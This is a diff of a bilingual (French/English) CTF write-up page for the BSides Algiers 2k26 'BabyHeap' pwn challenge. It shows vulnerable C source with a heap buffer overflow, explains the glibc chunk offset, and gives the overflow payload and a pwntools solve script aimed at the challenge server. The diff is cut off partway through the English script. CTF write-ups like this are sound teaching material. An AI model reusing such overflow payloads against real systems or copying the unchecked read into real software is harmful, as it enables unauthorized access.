@@ -79,7 +79,8 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>BabyHeap</h1>
-      <p class="article-deck">Un bio trop court déborde jusqu&#x27;au pointeur user situé à l&#x27;offset 0x30 : on écrit « admin » et win() affiche le flag.</p>
+      <p class="article-deck" data-lang-deck="fr">Un bio trop court déborde jusqu&#x27;au pointeur user situé à l&#x27;offset 0x30 : on écrit « admin » et win() affiche le flag.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>BabyHeap is a pwn warmup challenge (id 79, dynamic) by author t4k1, served at nc warmup-baby-heap.challenges.bsides.shellmates.club 12003. The dist.zip archive provides main.c, a Dockerfile and the binary chall. The statement…</p>
       <div class="article-meta">
         <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>4 min read</span>
         
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code">2. Analyse du code</a><ul class="toc-list"><li><a href="#taille-reelle-des-blocs">Taille réelle des blocs</a></li></ul></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-bio-qui-deborde-sur-le-compte-voisin">Une bio qui déborde sur le compte voisin</a></li><li><a href="#pourquoi-loffset-est-0x30-et-pas-0x20">Pourquoi l&rsquo;offset est 0x30 et pas 0x20</a></li><li><a href="#ecrire-admin-dans-le-chunk-voisin">Écrire &ldquo;admin&rdquo; dans le chunk voisin</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-bio-that-overflows-into-the-neighboring-account">A bio that overflows into the neighboring account</a></li><li><a href="#en-why-the-offset-is-0x30-and-not-0x20">Why the offset is 0x30 and not 0x20</a></li><li><a href="#en-writing-admin-into-the-neighboring-chunk">Writing &ldquo;admin&rdquo; into the neighboring chunk</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code">2. Analyse du code</a><ul class="toc-list"><li><a href="#taille-reelle-des-blocs">Taille réelle des blocs</a></li></ul></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-bio-qui-deborde-sur-le-compte-voisin">Une bio qui déborde sur le compte voisin</a></li><li><a href="#pourquoi-loffset-est-0x30-et-pas-0x20">Pourquoi l&rsquo;offset est 0x30 et pas 0x20</a></li><li><a href="#ecrire-admin-dans-le-chunk-voisin">Écrire &ldquo;admin&rdquo; dans le chunk voisin</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-bio-that-overflows-into-the-neighboring-account">A bio that overflows into the neighboring account</a></li><li><a href="#en-why-the-offset-is-0x30-and-not-0x20">Why the offset is 0x30 and not 0x20</a></li><li><a href="#en-writing-admin-into-the-neighboring-chunk">Writing &ldquo;admin&rdquo; into the neighboring chunk</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,19 +111,10 @@
     <button class="flag-copy" type="button" data-copy="shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
-<li><strong>ID :</strong> 79</li>
-<li><strong>Type :</strong> dynamic</li>
-</ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
-<blockquote>
-<p>Write a short bio. Only admin gets the flag.</p>
-</blockquote>
-<p>Le programme alloue un tampon pour une biographie (<code>bio</code>), puis un compte
-(<code>acc</code>) initialisé à <code>"guest"</code>. Il lit notre bio, puis affiche le nom du compte
-et donne le flag si ce nom vaut <code>"admin"</code>. Le code source est fourni.</p>
-<h2 id="2-analyse-du-code">2. Analyse du code</h2>
+      <div class="article-body" data-lang-body="fr">
+<p>BabyHeap est un challenge de warmup pwn (id 79, dynamic) de l&rsquo;auteur t4k1, exposé sur <code>nc warmup-baby-heap.challenges.bsides.shellmates.club 12003</code>. L&rsquo;archive <code>dist.zip</code> fournit <code>main.c</code>, un <code>Dockerfile</code> et le binaire <code>chall</code>. L&rsquo;énoncé tient en une phrase : « Write a short bio. Only admin gets the flag. » Le flag final est <code>shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}</code>.</p>
+<h2 id="une-bio-qui-deborde-sur-le-compte-voisin">Une bio qui déborde sur le compte voisin</h2>
+<p>Le programme alloue un tampon pour une biographie (<code>bio</code>), puis un compte (<code>acc</code>) initialisé à <code>"guest"</code>. Il lit notre bio, affiche le nom du compte et donne le flag si ce nom vaut <code>"admin"</code>. Le code source fourni est le suivant :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">struct</span><span class="w"> </span><span class="nc">account</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">user</span><span class="p">[</span><span class="mi">16</span><span class="p">];</span>
 <span class="p">};</span>
@@ -151,25 +142,16 @@ et donne le flag si ce nom vaut <code>"admin"</code>. Le code source est fourni.
 <span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Admins only.&quot;</span><span class="p">);</span>
 <span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
 <span class="p">}</span></code></pre></div>
-<p>Le bug est classique : <code>bio</code> fait 32 octets (<code>malloc(0x20)</code>) mais on lit
-<code>0x100</code> octets avec <code>read</code>. C&rsquo;est un <strong>heap buffer overflow</strong>.</p>
-<p>Les deux allocations sont faites l&rsquo;une après l&rsquo;autre sans libération : sur la
-pile de l&rsquo;allocateur (le <em>heap</em>), les deux blocs sont contigus. En débordant
-<code>bio</code>, on atteint donc le contenu de <code>acc-&gt;user</code>.</p>
-<h3 id="taille-reelle-des-blocs">Taille réelle des blocs</h3>
-<p>Attention à ne pas raisonner uniquement avec la taille demandée à <code>malloc</code>.
-Sur glibc x86-64 (ici Ubuntu 24.04, glibc 2.39) :</p>
+<p>Le bug est classique : <code>bio</code> fait 32 octets (<code>malloc(0x20)</code>) mais on lit <code>0x100</code> octets avec <code>read</code>. C&rsquo;est un <strong>heap buffer overflow</strong>. Les deux allocations sont faites l&rsquo;une après l&rsquo;autre sans libération : sur le tas, les deux blocs sont contigus. En débordant <code>bio</code>, on atteint donc le contenu de <code>acc-&gt;user</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de main() pour BabyHeap" src="../assets/img/bsides/ghidra-babyheap.png"></p>
+<p><em>Capture Ghidra : <code>main()</code> lit une bio puis vérifie <code>acc-&gt;user</code> pour appeler <code>win()</code>.</em></p>
+<h2 id="pourquoi-loffset-est-0x30-et-pas-0x20">Pourquoi l&rsquo;offset est 0x30 et pas 0x20</h2>
+<p>Il ne faut pas raisonner uniquement avec la taille demandée à <code>malloc</code>. Sur glibc x86-64 (ici Ubuntu 24.04, glibc 2.39) :</p>
 <ul>
-<li><code>malloc(0x20)</code> réserve un chunk de taille <code>0x30</code> (en-tête de 0x10 octets
-  compris, avec alignement sur 16 octets) ;</li>
-<li><code>malloc(sizeof(struct account))</code> = <code>malloc(0x10)</code> réserve un chunk de taille
-  <code>0x20</code>.</li>
+<li><code>malloc(0x20)</code> réserve un chunk de taille <code>0x30</code>, en-tête de <code>0x10</code> octets compris, avec alignement sur 16 octets ;</li>
+<li><code>malloc(sizeof(struct account))</code> = <code>malloc(0x10)</code> réserve un chunk de taille <code>0x20</code>.</li>
 </ul>
-<p>L&rsquo;espace utilisateur de <code>bio</code> commence à <code>chunk_bio + 0x10</code>. Le chunk suivant
-(<code>acc</code>) commence à <code>chunk_bio + 0x30</code>, et son espace utilisateur à
-<code>chunk_bio + 0x40</code>. Il y a donc <strong>0x30 octets entre <code>bio</code> et <code>acc-&gt;user</code></strong>.</p>
-<p>On peut le vérifier empiriquement en local avec un faux <code>flag.txt</code>, en testant
-plusieurs offsets :</p>
+<p>L&rsquo;espace utilisateur de <code>bio</code> commence à <code>chunk_bio + 0x10</code>. Le chunk suivant (<code>acc</code>) commence à <code>chunk_bio + 0x30</code>, et son espace utilisateur à <code>chunk_bio + 0x40</code>. Il y a donc <strong>0x30 octets entre <code>bio</code> et <code>acc-&gt;user</code></strong>. On peut le vérifier empiriquement en local avec un faux <code>flag.txt</code>, en testant plusieurs offsets :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -201,52 +183,151 @@ plusieurs offsets :</p>
 </tr>
 </tbody>
 </table></div>
-<p>À l&rsquo;offset <code>0x30</code>, on écrase aussi l&rsquo;en-tête du chunk <code>acc</code> (entre <code>bio</code> et
-<code>acc-&gt;user</code>) avec des <code>A</code>. Ce n&rsquo;est pas grave ici : après le débordement, le
-programme n&rsquo;appelle plus <code>malloc</code>/<code>free</code> ; il se contente de lire <code>acc-&gt;user</code>
-avec <code>strcmp</code> et <code>printf</code>.</p>
-<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de main() pour BabyHeap" src="../assets/img/bsides/ghidra-babyheap.png"></p>
-<p><em>Capture Ghidra : <code>main()</code> lit un bio puis vérifie <code>acc-&gt;user</code> pour appeler <code>win()</code>.</em></p>
-<h2 id="3-exploitation">3. Exploitation</h2>
-<p>Payload : <code>b"A" * 0x30 + b"admin\x00"</code>.</p>
-<p>Le <code>\x00</code> final est important : <code>strcmp</code> compare des chaînes terminées par un
-octet nul. Si l&rsquo;on envoie un saut de ligne ou plus d&rsquo;octets après <code>"admin"</code>,
-la chaîne ne vaut plus exactement <code>"admin"</code>.</p>
-<p>Script complet dans <code>challenges/warmup/babyheap/solve.py</code> :</p>
-<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
-
-<span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s2">&quot;warmup-baby-heap.challenges.bsides.shellmates.club&quot;</span><span class="p">,</span> <span class="mi">12003</span><span class="p">)</span>
-<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Bio: &quot;</span><span class="p">)</span>
-<span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mh">0x30</span> <span class="o">+</span> <span class="sa">b</span><span class="s2">&quot;admin</span><span class="se">\x00</span><span class="s2">&quot;</span><span class="p">)</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span></code></pre></div>
-<p>Sortie obtenue :</p>
+<p>À l&rsquo;offset <code>0x30</code>, on écrase aussi l&rsquo;en-tête du chunk <code>acc</code> (entre <code>bio</code> et <code>acc-&gt;user</code>) avec des <code>A</code>. Ce n&rsquo;est pas grave ici : après le débordement, le programme n&rsquo;appelle plus <code>malloc</code>/<code>free</code> ; il se contente de lire <code>acc-&gt;user</code> avec <code>strcmp</code> et <code>printf</code>.</p>
+<h2 id="ecrire-admin-dans-le-chunk-voisin">Écrire &ldquo;admin&rdquo; dans le chunk voisin</h2>
+<p>Le payload est donc <code>b"A" * 0x30 + b"admin\x00"</code>. Le <code>\x00</code> final est important : <code>strcmp</code> compare des chaînes terminées par un octet nul. Si l&rsquo;on envoie un saut de ligne ou des octets supplémentaires après <code>"admin"</code>, la chaîne ne vaut plus exactement <code>"admin"</code>. Avec ce payload, le programme affiche <code>Logged in as: admin</code>, la comparaison réussit et <code>win()</code> vide <code>flag.txt</code> sur la sortie :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Logged in as: admin
 shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}</code></pre></div>
-<h2 id="4-pourquoi-ca-marche">4. Pourquoi ça marche</h2>
-<p><code>read(0, bio, 0x100)</code> écrit au-delà des 32 octets utiles de <code>bio</code> et traverse
-l&rsquo;en-tête du chunk voisin. À l&rsquo;offset <code>0x30</code>, on tombe sur <code>acc-&gt;user</code>, qui
-contenait <code>"guest"</code>. On le remplace par <code>"admin\0"</code>, puis le programme
-affiche <code>acc-&gt;user</code> et compare <code>strcmp(acc-&gt;user, "admin") == 0</code> : la condition
-est vraie, <code>win()</code> affiche le flag.</p>
-<h2 id="5-pieges-de-debutant">5. Pièges de débutant</h2>
+<h2 id="le-script-complet">Le script complet</h2>
+<p>Le script de résolution, <code>challenges/warmup/babyheap/solve.py</code>, gère un mode local avec l&rsquo;argument <code>local</code> et se connecte sinon au service distant. Il attend le prompt <code>Bio:</code>, envoie le payload et récupère toute la sortie avant d&rsquo;extraire le flag au format <code>shellmates{...}</code> :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span>
+<span class="n">os</span><span class="o">.</span><span class="n">chdir</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;warmup-baby-heap.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">12003</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+    <span class="c1"># bio = malloc(0x20) puis acc = malloc(0x10), adjacents.</span>
+    <span class="c1"># read(0, bio, 0x100) déborde sur acc : offset 0x30 jusqu&#39;à acc-&gt;user.</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Bio: &quot;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mh">0x30</span> <span class="o">+</span> <span class="sa">b</span><span class="s2">&quot;admin</span><span class="se">\x00</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="le-flag">Le flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<p>BabyHeap is a pwn warmup challenge (id 79, dynamic) by author t4k1, served at <code>nc warmup-baby-heap.challenges.bsides.shellmates.club 12003</code>. The <code>dist.zip</code> archive provides <code>main.c</code>, a <code>Dockerfile</code> and the binary <code>chall</code>. The statement is a single sentence: &ldquo;Write a short bio. Only admin gets the flag.&rdquo; The final flag is <code>shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}</code>.</p>
+<h2 id="en-a-bio-that-overflows-into-the-neighboring-account">A bio that overflows into the neighboring account</h2>
+<p>The program allocates a buffer for a bio (<code>bio</code>), then an account (<code>acc</code>) initialized to <code>"guest"</code>. It reads our bio, prints the account name and hands out the flag if that name equals <code>"admin"</code>. The provided source code is:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">struct</span><span class="w"> </span><span class="nc">account</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">user</span><span class="p">[</span><span class="mi">16</span><span class="p">];</span>
+<span class="p">};</span>
+
+<span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">win</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">128</span><span class="p">];</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="s">&quot;flag.txt&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">O_RDONLY</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">ssize_t</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">read</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">n</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="n">n</span><span class="p">);</span>
+<span class="w">    </span><span class="n">_exit</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="p">...</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">bio</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">malloc</span><span class="p">(</span><span class="mh">0x20</span><span class="p">);</span>
+<span class="w">    </span><span class="k">struct</span><span class="w"> </span><span class="nc">account</span><span class="w"> </span><span class="o">*</span><span class="n">acc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">malloc</span><span class="p">(</span><span class="k">sizeof</span><span class="p">(</span><span class="k">struct</span><span class="w"> </span><span class="nc">account</span><span class="p">));</span>
+<span class="w">    </span><span class="n">strcpy</span><span class="p">(</span><span class="n">acc</span><span class="o">-&gt;</span><span class="n">user</span><span class="p">,</span><span class="w"> </span><span class="s">&quot;guest&quot;</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Bio: &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">bio</span><span class="p">,</span><span class="w"> </span><span class="mh">0x100</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Logged in as: %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">acc</span><span class="o">-&gt;</span><span class="n">user</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strcmp</span><span class="p">(</span><span class="n">acc</span><span class="o">-&gt;</span><span class="n">user</span><span class="p">,</span><span class="w"> </span><span class="s">&quot;admin&quot;</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span>
+<span class="w">        </span><span class="n">win</span><span class="p">();</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Admins only.&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p>The bug is classic: <code>bio</code> is 32 bytes (<code>malloc(0x20)</code>) but <code>read</code> reads <code>0x100</code> bytes. This is a <strong>heap buffer overflow</strong>. Both allocations happen back to back with no free in between: on the heap, the two chunks are adjacent. By overflowing <code>bio</code>, we reach the contents of <code>acc-&gt;user</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — decompilation of main() for BabyHeap" src="../assets/img/bsides/ghidra-babyheap.png"></p>
+<p><em>Ghidra screenshot: <code>main()</code> reads a bio then checks <code>acc-&gt;user</code> to call <code>win()</code>.</em></p>
+<h2 id="en-why-the-offset-is-0x30-and-not-0x20">Why the offset is 0x30 and not 0x20</h2>
+<p>You must not reason solely with the size requested from <code>malloc</code>. On glibc x86-64 (here Ubuntu 24.04, glibc 2.39):</p>
 <ul>
-<li><strong>Utiliser <code>0x20</code> comme offset.</strong> <code>malloc(0x20)</code> ne signifie pas que le bloc
-  suivant commence 0x20 octets plus loin dans l&rsquo;espace utilisateur : il faut
-  compter les métadonnées et l&rsquo;alignement des chunks.</li>
-<li><strong>Oublier le terminateur nul après <code>"admin"</code>.</strong> Avec un <code>\n</code>, on obtient
-  <code>"admin\n"</code>, et <code>strcmp</code> avec <code>"admin"</code> échoue.</li>
-<li><strong>S&rsquo;inquiéter d&rsquo;avoir corrompu l&rsquo;en-tête du chunk.</strong> C&rsquo;est normal de
-  l&rsquo;écraser en débordant ; il faut simplement vérifier qu&rsquo;aucune opération
-  heap n&rsquo;a lieu ensuite. Ici, c&rsquo;est le cas.</li>
-<li><strong>Croire qu&rsquo;il faut un <code>free</code> ou un pointeur à détourner.</strong> Le challenge
-  repose uniquement sur la contiguïté des allocations et sur la comparaison
-  qui suit.</li>
+<li><code>malloc(0x20)</code> reserves a chunk of size <code>0x30</code>, including the <code>0x10</code>-byte header, aligned on 16 bytes;</li>
+<li><code>malloc(sizeof(struct account))</code> = <code>malloc(0x10)</code> reserves a chunk of size <code>0x20</code>.</li>
 </ul>
-<h2 id="6-fichiers-produits">6. Fichiers produits</h2>
-<ul>
-<li><code>challenges/warmup/babyheap/solve.py</code> — exploit testé contre le service distant</li>
-<li><code>challenges/warmup/babyheap/chall</code> — binaire extrait de <code>dist.zip</code></li>
-</ul>
+<p>The user area of <code>bio</code> starts at <code>chunk_bio + 0x10</code>. The next chunk (<code>acc</code>) starts at <code>chunk_bio + 0x30</code>, and its user area at <code>chunk_bio + 0x40</code>. So there are <strong>0x30 bytes between <code>bio</code> and <code>acc-&gt;user</code></strong>. We can check this empirically locally with a fake <code>flag.txt</code>, trying several offsets:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Offset before <code>"admin"</code></th>
+<th>Displayed result</th>
+<th>Interpretation</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>0x20</code></td>
+<td><code>guest</code></td>
+<td>does not reach <code>acc</code></td>
+</tr>
+<tr>
+<td><code>0x28</code></td>
+<td><code>guest</code></td>
+<td>does not reach <code>acc-&gt;user</code></td>
+</tr>
+<tr>
+<td><code>0x30</code></td>
+<td><code>admin</code> then flag</td>
+<td>correct offset</td>
+</tr>
+<tr>
+<td><code>0x38</code></td>
+<td><code>AAAAAAAAadmin</code></td>
+<td>wrote in the middle of <code>acc-&gt;user</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>At offset <code>0x30</code>, we also overwrite the header of the <code>acc</code> chunk (between <code>bio</code> and <code>acc-&gt;user</code>) with <code>A</code>s. That is harmless here: after the overflow, the program performs no further <code>malloc</code>/<code>free</code>; it simply reads <code>acc-&gt;user</code> through <code>strcmp</code> and <code>printf</code>.</p>
+<h2 id="en-writing-admin-into-the-neighboring-chunk">Writing &ldquo;admin&rdquo; into the neighboring chunk</h2>
+<p>The payload is therefore <code>b"A" * 0x30 + b"admin\x00"</code>. The trailing <code>\x00</code> matters: <code>strcmp</code> compares NUL-terminated strings. If we send a newline or extra bytes after <code>"admin"</code>, the string no longer equals exactly <code>"admin"</code>. With this payload the program prints <code>Logged in as: admin</code>, the comparison succeeds and <code>win()</code> dumps <code>flag.txt</code> to stdout:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Logged in as: admin
+shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}</code></pre></div>
+<h2 id="en-the-complete-script">The complete script</h2>
+<p>The solving script, <code>challenges/warmup/babyheap/solve.py</code>, supports a local mode with the <code>local</code> argument and otherwise connects to the remote service. It waits for the <code>Bio:</code> prompt, sends the payload and collects the full output before extracting the flag in the <code>shellmates{...}</code> format:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span>
+<span class="n">os</span><span class="o">.</span><span class="n">chdir</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+
